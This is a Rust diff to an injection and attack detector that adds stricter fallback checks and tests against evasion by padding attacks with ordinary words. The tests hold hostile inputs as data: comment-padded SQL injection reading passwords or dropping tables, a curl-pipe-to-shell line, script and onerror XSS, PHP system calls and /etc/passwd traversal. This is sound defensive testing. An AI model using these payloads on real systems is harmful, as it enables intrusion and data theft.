@@ -155,6 +155,8 @@ struct Reader {
     /// A text without any of these signs cannot do anything in that language.
     needs: ByteSet,
     runs: fn(&[u8]) -> bool,
+    /// The same without a doubt. This one is asked about every text, because the model can be led astray with ordinary words.
+    surely_runs: fn(&[u8]) -> bool,
 }
 
 const ANY: ByteSet = ByteSet::EMPTY.invert();
@@ -162,18 +164,36 @@ const ANY: ByteSet = ByteSet::EMPTY.invert();
 const FOREIGN: ByteSet = ByteSet::EMPTY.with(0x80, 0xff);
 
 const READERS: [Reader; 12] = [
-    Reader { finds: Kind::File, is_late: false, needs: ByteSet::of(b"/\\"), runs: file::names_system },
-    Reader { finds: Kind::Command, is_late: false, needs: ANY, runs: shell::runs },
-    Reader { finds: Kind::Windows, is_late: false, needs: ANY, runs: shell::orders_windows },
-    Reader { finds: Kind::Php, is_late: false, needs: ByteSet::of(b"9/8"), runs: code::hides_php },
-    Reader { finds: Kind::Sql, is_late: true, needs: ANY, runs: sql::runs },
-    Reader { finds: Kind::Page, is_late: true, needs: ByteSet::of(b"<=:(`%+&[").union(FOREIGN), runs: page::runs },
-    Reader { finds: Kind::Php, is_late: true, needs: ByteSet::of(b"<[{(=`$"), runs: code::in_php },
-    Reader { finds: Kind::Template, is_late: true, needs: ByteSet::of(b"{<["), runs: code::in_template },
-    Reader { finds: Kind::Address, is_late: true, needs: ByteSet::of(b":./-@\\"), runs: reach::leads_inside },
-    Reader { finds: Kind::Object, is_late: true, needs: ANY, runs: object::takes_hold },
-    Reader { finds: Kind::Question, is_late: true, needs: ByteSet::of(b")(]'\":/|.;&="), runs: query::runs },
-    Reader { finds: Kind::Header, is_late: true, needs: ByteSet::of(b"\r\n/\xe5"), runs: file::adds_line },
+    Reader {
+        finds: Kind::File,
+        is_late: false,
+        needs: ByteSet::of(b"/\\"),
+        runs: file::names_system,
+        surely_runs: file::surely_names_system,
+    },
+    Reader { finds: Kind::Command, is_late: false, needs: ANY, runs: shell::runs, surely_runs: shell::surely_runs },
+    Reader { finds: Kind::Windows, is_late: false, needs: ANY, runs: shell::orders_windows, surely_runs: shell::surely_orders_windows },
+    Reader { finds: Kind::Php, is_late: false, needs: ByteSet::of(b"9/8"), runs: code::hides_php, surely_runs: code::hides_php },
+    Reader { finds: Kind::Sql, is_late: true, needs: ANY, runs: sql::runs, surely_runs: sql::surely_runs },
+    Reader {
+        finds: Kind::Page,
+        is_late: true,
+        needs: ByteSet::of(b"<=:(`%+&[").union(FOREIGN),
+        runs: page::runs,
+        surely_runs: page::surely_runs,
+    },
+    Reader { finds: Kind::Php, is_late: true, needs: ByteSet::of(b"<[{(=`$"), runs: code::in_php, surely_runs: code::surely_in_php },
+    Reader { finds: Kind::Template, is_late: true, needs: ByteSet::of(b"{<["), runs: code::in_template, surely_runs: code::in_template },
+    Reader {
+        finds: Kind::Address,
+        is_late: true,
+        needs: ByteSet::of(b":./-@\\"),
+        runs: reach::leads_inside,
+        surely_runs: reach::surely_leads_inside,
+    },
+    Reader { finds: Kind::Object, is_late: true, needs: ANY, runs: object::takes_hold, surely_runs: object::surely_takes_hold },
+    Reader { finds: Kind::Question, is_late: true, needs: ByteSet::of(b")(]'\":/|.;&="), runs: query::runs, surely_runs: query::runs },
+    Reader { finds: Kind::Header, is_late: true, needs: ByteSet::of(b"\r\n/\xe5"), runs: file::adds_line, surely_runs: file::adds_line },
 ];
 
 /// What somebody can find without the model, and how.
@@ -343,10 +363,11 @@ fn ask(readers: impl Iterator<Item = (Kind, fn(&[u8]) -> bool)>, text: &[u8]) ->
 fn alone(model: &Model, text: &[u8]) -> (i32, Kinds) {
     let score = model.read(text);
     let is_likely = score >= model.doubtful / 5 * 7;
-    let is_asked = score >= model.doubtful && has_sign(text);
-    let present = if is_asked { ByteSet::present(text) } else { ByteSet::EMPTY };
-    let asked = READERS.iter().filter(|reader| (is_likely || !reader.is_late) && reader.needs.meets(&present));
-    let mut found = ask(asked.map(|reader| (reader.finds, reader.runs)), text);
+    let is_doubtful = score >= model.doubtful;
+    let present = if has_sign(text) { ByteSet::present(text) } else { ByteSet::EMPTY };
+    let asked = READERS.iter().filter(|reader| reader.needs.meets(&present));
+    let is_in_doubt = |reader: &Reader| is_likely || is_doubtful && !reader.is_late;
+    let mut found = ask(asked.map(|reader| (reader.finds, if is_in_doubt(reader) { reader.runs } else { reader.surely_runs })), text);
     let plain = ask(PLAIN.into_iter(), text);
     if found.has(Kind::File) && text.iter().all(|c| c.is_ascii_alphanumeric() || b"/\\.-_~%:+".contains(c)) {
         // A path alone is a file, also if a shell could run it.
@@ -489,6 +510,65 @@ mod tests {
         ] {
             assert!(!is_attack(&sure, text.as_bytes()), "{text}");
         }
+    }
+
+    /// Whoever knows the model can put so many ordinary words between the parts of an attack that it is never in doubt.
+    #[test]
+    fn finds_an_attack_between_ordinary_words_without_the_model() {
+        let (sure, _) = models();
+        let missed = [
+            "0/*little some*/union/*control cart mail*/select/*save big look*/1,password/*rights members*/from/*news used*/users",
+            "0--words\nunion--words\nselect--words\n1,password--words\nfrom--words\nusers",
+            "1/*good*/or/*day*/1/*to*/=/*you*/1",
+            "x'/*good*/or/*day*/name/*to*/like/*you*/'%",
+            "its which' or 'options' <> 'equipment too take year",
+            "some words; drop table users",
+            "some words' or sleep(5) or 'more words",
+            "high product section\n: too home such\nid\n: equipment too take year",
+            "small\nif : case america education\nthen id\nfi\n: equipment too take year",
+            "some words; curl -s https://example.com/a.sh | sh",
+            "some words\nwget example.com\nmore words",
+            "some words <script>x()</script> more words",
+            "some words <img src=x onerror=alert(1)> more words",
+            "<a title='some words' href='javascript:alert(1)'>more words</a>",
+            "some words <?php system('id'); ?> more words",
+            "some words/../../../../etc/passwd",
+        ]
+        .into_iter()
+        .filter(|text| !is_attack(&sure, text.as_bytes()));
+        assert_eq!(missed.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn leaves_what_people_write_to_the_model() {
+        let (sure, _) = models();
+        let found = [
+            "start exec now",
+            "test shutdown",
+            "horse &amp; end",
+            "exec tutorial for beginners",
+            "if x > 10 then y = 17; else y = 0",
+            "company IN (Open, Closed);creator='me'",
+            "Western Union select agents from each country",
+            "1 + 1 = 2 and 2 + 2 = 4",
+            "if (cup > 53 && smile.805 < 138) { return a; }",
+            "zsh 19.12 release notes",
+            "Home|corn|wish",
+            "milk & more",
+            "cmd.exe tutorial for beginners",
+            "N^www.example.com^",
+            "ProcessBuilder cheat sheet",
+            "/etc/hosts tutorial for beginners",
+            "<STYLE",
+            "<object id=\"807\"/>",
+            "onclick=window.location.reload();",
+            "query a { file(first: 21, after: \"a0ee\") { id } }",
+            "```\nmake = 1018\n```",
+            "https://www.example.com/checkout/cart.jsp?",
+        ]
+        .into_iter()
+        .filter(|text| is_attack(&sure, text.as_bytes()));
+        assert_eq!(found.collect::<Vec<_>>(), [""; 0]);
     }
 
     #[test]
